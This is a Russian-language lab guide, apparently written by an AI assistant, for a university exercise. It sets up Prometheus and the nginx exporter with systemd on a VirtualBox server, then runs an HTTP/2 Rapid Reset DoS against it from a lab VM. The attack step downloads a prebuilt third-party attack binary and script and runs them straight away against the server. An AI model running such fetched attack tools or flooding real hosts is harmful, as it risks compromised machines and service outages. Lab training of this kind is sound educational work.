@@ -1,0 +1,266 @@
+# Гайд по выполнению ПЗ №3 — Prometheus + атака HTTP/2 Rapid Reset
+
+Твои исходные данные (шифр 005, третья цифра — **5**, фамилия **Krivonosov**):
+
+| Параметр | Значение |
+|---|---|
+| Сеть NatNetwork | 192.168.25.0/24 |
+| DHCP-диапазон | 192.168.25.10–192.168.25.20 |
+| IP «Krivonosov Router» (внутр.) | 192.168.25.252 |
+| IP «Krivonosov server» (статич., из ПЗ2) | 192.168.25.250 |
+| Имена ВМ | `Krivonosov Router`, `Krivonosov server`, `Krivonosov Ubuntu` |
+
+Везде ниже — **одна цель: минимум ручной рутины, максимум через systemd-юниты**, потому что именно systemd-юниты с `enable` переживают перезагрузку сам по себе. Всё, что выполняется "одноразовой командой" (временные `sysctl -w`, временные `iptables`, временный `ufw allow` без сохранения) — я заменяю на запись в конфиг-файл или добавляю явное сохранение.
+
+---
+
+## Шаг 0. Запуск виртуальных машин (GUI)
+
+1. Открой **Oracle VM VirtualBox**.
+2. В списке слева выдели `Krivonosov Router` → нажми зелёную стрелку **Start** (или ПКМ → Start → Normal Start). Дождись загрузки.
+3. То же самое для `Krivonosov server`.
+4. Для атакующей машины: если `Krivonosov Ubuntu` ещё не создана — ПКМ по базовому шаблону Ubuntu-клиента (который использовался в ПЗ1 для проверки DHCP) → **Clone...** → имя `Krivonosov Ubuntu` → поставь галку **Full Clone** → Next → Clone. Зайди в **Settings → Network → Adapter 1** → Attached to: **NAT Network** → Name: `NatNetwork_Krivonosov` → OK → Start.
+5. На `Krivonosov Ubuntu` проверь, что адрес выдан по DHCP: `ip a` — должен быть адрес из диапазона 192.168.25.10–192.168.25.20.
+
+---
+
+## Шаг 1. Установка и настройка на `Krivonosov server`
+
+Подключись по SSH к серверу (или через консоль VirtualBox), создай файл `setup_prometheus.sh` и вставь туда весь скрипт целиком одной командой:
+
+```bash
+cat > setup_prometheus.sh << 'SCRIPT_EOF'
+#!/usr/bin/env bash
+set -e
+
+SURNAME="Krivonosov"
+NGINX_EXPORTER_PORT="9114"
+STUB_PORT="8080"
+
+echo ">>> 1. Конфиг stub_status для nginx-exporter"
+sudo tee /etc/nginx/sites-enabled/metrics > /dev/null << EOF
+server {
+        listen 127.0.0.1:${STUB_PORT};
+        server_name _;
+        location /stub_status {
+        stub_status;
+        }
+}
+EOF
+sudo nginx -t
+sudo systemctl reload nginx
+
+echo ">>> 2. Проверяем, что HTTP/2 уже включён (должно быть сделано в ПЗ2)"
+if ! sudo grep -q "http2" /etc/nginx/sites-available/default; then
+    echo "ВНИМАНИЕ: http2 не найден в конфиге — добавляю"
+    sudo sed -i 's/listen 443 ssl default_server;/listen 443 ssl http2 default_server;/' /etc/nginx/sites-available/default
+    sudo sed -i 's/listen \[::\]:443 ssl default_server;/listen [::]:443 ssl http2 default_server;/' /etc/nginx/sites-available/default
+    sudo nginx -t
+    sudo systemctl reload nginx
+else
+    echo "OK: http2 уже настроен"
+fi
+
+echo ">>> 3. Установка NGINX Prometheus Exporter (snap)"
+sudo snap install nginx-prometheus-exporter
+
+echo ">>> 4. Пользователь/группа nginx_exporter"
+sudo groupadd --system nginx_exporter 2>/dev/null || true
+sudo useradd -s /sbin/nologin --system -g nginx_exporter nginx_exporter 2>/dev/null || true
+sudo mkdir -p /home/nginx_exporter
+sudo chown -R nginx_exporter:nginx_exporter /home/nginx_exporter
+
+echo ">>> 5. systemd socket для nginx-exporter"
+sudo tee /etc/systemd/system/nginx-exporter.socket > /dev/null << EOF
+[Unit]
+Description=NGINX Prometheus Exporter
+[Socket]
+ListenStream=0.0.0.0:${NGINX_EXPORTER_PORT}
+[Install]
+WantedBy=sockets.target
+EOF
+
+echo ">>> 6. systemd service для nginx-exporter"
+sudo tee /etc/systemd/system/nginx-exporter.service > /dev/null << EOF
+[Unit]
+Description=NGINX Prometheus Exporter
+Requires=nginx-exporter.socket
+[Service]
+User=nginx_exporter
+ExecStart=/snap/bin/nginx-prometheus-exporter --nginx.scrape-uri=http://127.0.0.1:${STUB_PORT}/stub_status --web.systemd-socket
+[Install]
+WantedBy=multi-user.target
+EOF
+
+sudo systemctl daemon-reload
+sudo systemctl enable nginx-exporter.socket nginx-exporter.service
+sudo systemctl start nginx-exporter.socket nginx-exporter.service
+
+echo ">>> 7. Пользователь/группа prometheus"
+sudo groupadd --system prometheus 2>/dev/null || true
+sudo useradd -s /sbin/nologin --system -g prometheus prometheus 2>/dev/null || true
+sudo mkdir -p /etc/prometheus /var/lib/prometheus
+
+echo ">>> 8. Скачивание и установка Prometheus"
+cd /tmp
+wget -q https://github.com/prometheus/prometheus/releases/download/v2.43.0/prometheus-2.43.0.linux-amd64.tar.gz
+tar xzf prometheus-2.43.0.linux-amd64.tar.gz
+cd prometheus-2.43.0.linux-amd64
+
+sudo mv -f prometheus /usr/local/bin/
+sudo mv -f promtool /usr/local/bin/
+sudo chown prometheus:prometheus /usr/local/bin/prometheus /usr/local/bin/promtool
+
+sudo mkdir -p /etc/prometheus/consoles /etc/prometheus/console_libraries
+sudo cp -r consoles/* /etc/prometheus/consoles/
+sudo cp -r console_libraries/* /etc/prometheus/console_libraries/
+
+echo ">>> 9. Конфиг prometheus.yml"
+sudo tee /etc/prometheus/prometheus.yml > /dev/null << EOF
+global:
+  scrape_interval: 1s
+  evaluation_interval: 1s
+  scrape_timeout: 1s
+  external_labels:
+    monitor: '${SURNAME}-project'
+scrape_configs:
+  - job_name: "nginx"
+    static_configs:
+      - targets: ["127.0.0.1:${NGINX_EXPORTER_PORT}"]
+    metrics_path: "/metrics"
+    scrape_interval: 1s
+EOF
+
+sudo chown -R prometheus:prometheus /etc/prometheus /var/lib/prometheus
+
+echo ">>> 10. systemd service для prometheus"
+sudo tee /etc/systemd/system/prometheus.service > /dev/null << EOF
+[Unit]
+Description=Prometheus
+Wants=network-online.target
+After=network-online.target
+[Service]
+User=prometheus
+Group=prometheus
+Type=simple
+ExecStart=/usr/local/bin/prometheus \\
+        --config.file /etc/prometheus/prometheus.yml \\
+        --storage.tsdb.path /var/lib/prometheus/ \\
+        --web.console.templates=/etc/prometheus/consoles \\
+        --web.console.libraries=/etc/prometheus/console_libraries
+[Install]
+WantedBy=multi-user.target
+EOF
+
+sudo systemctl daemon-reload
+sudo systemctl enable prometheus
+sudo systemctl start prometheus
+
+echo ">>> 11. Открываем порты в файрволе (если активен ufw)"
+if sudo ufw status | grep -q "Status: active"; then
+    sudo ufw allow 9090/tcp
+    sudo ufw allow 9114/tcp
+    echo "Правила ufw добавлены — они persist'ятся автоматически в /etc/ufw"
+fi
+
+echo ">>> ГОТОВО. Проверка:"
+curl -s http://127.0.0.1:${STUB_PORT}/stub_status
+echo "---"
+curl -s http://127.0.0.1:${NGINX_EXPORTER_PORT}/metrics | grep nginx_http_requests_total
+echo "---"
+sudo systemctl is-enabled nginx-exporter.socket nginx-exporter.service prometheus
+sudo ss -tlpn
+SCRIPT_EOF
+
+chmod +x setup_prometheus.sh
+./setup_prometheus.sh
+```
+
+**Почему это сохранится после перезагрузки:**
+- `systemctl enable nginx-exporter.socket nginx-exporter.service prometheus` — юниты стартуют сами на боевом запуске ОС, этого достаточно, вручную `start` после ребута не нужен.
+- `ufw allow` пишет правило в `/etc/ufw/user.rules`, оно переживает ребут без доп. действий.
+- Конфиги (`/etc/prometheus/prometheus.yml`, unit-файлы) — просто файлы на диске, они не "теряются" сами по себе.
+
+### Что снять в отчёт по п.2.1–2.3 (просто вызови эти команды и сделай скриншоты):
+```bash
+cat /etc/nginx/sites-enabled/metrics
+cat /etc/systemd/system/nginx-exporter.socket
+cat /etc/systemd/system/nginx-exporter.service
+sudo systemctl status nginx-exporter.socket
+sudo systemctl status nginx-exporter.service
+curl http://127.0.0.1:9114/metrics
+curl http://127.0.0.1:8080/stub_status
+sudo ss -tlpn
+cat /etc/prometheus/prometheus.yml
+cat /etc/systemd/system/prometheus.service
+sudo systemctl status prometheus
+```
+
+### Шаг 1.4 — подключение к веб-интерфейсу Prometheus (GUI)
+В браузере на хосте (или на `Krivonosov Ubuntu`, если прямой доступ с хоста не настроен — см. раздел «Если не достучаться с хоста» ниже) открой:
+
+```
+http://192.168.25.250:9090
+```
+
+В строке запроса введи `up` → **Execute** → вкладка **Table**: должна быть строка `job="nginx"` со значением `1`. Сделай скриншот для отчёта (аналог рис. 3.11).
+
+#### Если не достучаться с хоста (порт недоступен снаружи NatNetwork)
+Это бывает, если твой адаптер — именно NatNetwork (изолированная сеть), а не обычный NAT. Правила пробрасываются так, и они **сохраняются автоматически** в конфиге VirtualBox (файл `.vbox`), доп. действий для персистентности не нужно:
+1. VirtualBox → меню **File → Preferences... → Network** → вкладка **NAT Networks** → выдели `NatNetwork_Krivonosov` → кнопка-шестерёнка (Edit) → вкладка **Port Forwarding**.
+2. Добавь правило (кнопка **+**): Name `prometheus`, Protocol TCP, Host IP пусто, Host Port `9090`, Guest IP `192.168.25.250`, Guest Port `9090`.
+3. Аналогично добавь правило для `9114` (экспортер), если нужно проверить его снаружи.
+4. OK → OK. Теперь с хоста открывается `http://127.0.0.1:9090`.
+
+---
+
+## Шаг 2. Атака HTTP/2 Rapid Reset (с `Krivonosov Ubuntu`)
+
+На ВМ `Krivonosov Ubuntu` выполни:
+
+```bash
+cat > run_attack.sh << 'SCRIPT_EOF'
+#!/usr/bin/env bash
+set -e
+
+TARGET="https://192.168.25.250:443"
+REQUESTS=1000
+
+wget -q -O rapidresetclient https://github.com/Millen93/HTTP-2.0-Rapid-Reset-Attack-Laboratory/raw/main/dos_script/rapidresetclient
+chmod +x rapidresetclient
+
+wget -q -O attack.sh https://raw.githubusercontent.com/Millen93/HTTP-2.0-Rapid-Reset-Attack-Laboratory/main/dos_script/attack.sh
+chmod +x attack.sh
+
+./attack.sh -u "${TARGET}" -r ${REQUESTS}
+SCRIPT_EOF
+
+chmod +x run_attack.sh
+./run_attack.sh
+```
+
+Скрипту нужен в той же директории бинарник `rapidresetclient` — он уже скачан рядом, `attack.sh` найдёт его по относительному пути (если не найдёт — проверь `ls -la`, оба файла должны лежать в одной папке, и `rapidresetclient` должен быть исполняемым).
+
+## Шаг 3. Наблюдение атаки в Prometheus (GUI)
+
+Пока атака идёт (или сразу после), в браузере:
+1. Открой `http://192.168.25.250:9090` (или `http://127.0.0.1:9090`, если настроен проброс).
+2. Вкладка **Graph**.
+3. В поле запроса введи:
+```
+increase(nginx_http_requests_total[5m])
+```
+4. Нажми **Execute**, перейди на вкладку **Graph** (не Table) — увидишь резкий скачок количества запросов за время атаки (аналог рис. 3.13).
+5. Сделай скриншот для отчёта.
+
+---
+
+## Чеклист отчёта (п. 3.3 методички)
+
+1. Цель работы.
+2. Для каждого пункта 2.1–2.4 и 3.1–3.2 — вывод соответствующих команд/скриншотов, как указано в шагах выше.
+3. Скриншот окна VirtualBox со всеми тремя запущенными ВМ (`Krivonosov Router`, `Krivonosov server`, `Krivonosov Ubuntu`).
+4. Вывод по работе — пара предложений о том, как Prometheus позволил увидеть всплеск `nginx_http_requests_total` при DoS-атаке Rapid Reset.
+5. Ответы на контрольные вопросы 1–9 (теория, бери из раздела 3.1 методички, своими словами).
+
+Если нужно, могу отдельно расписать ответы на контрольные вопросы или дописать аналогичный автоматизированный скрипт под Grafana/Alertmanager, если это понадобится дальше.
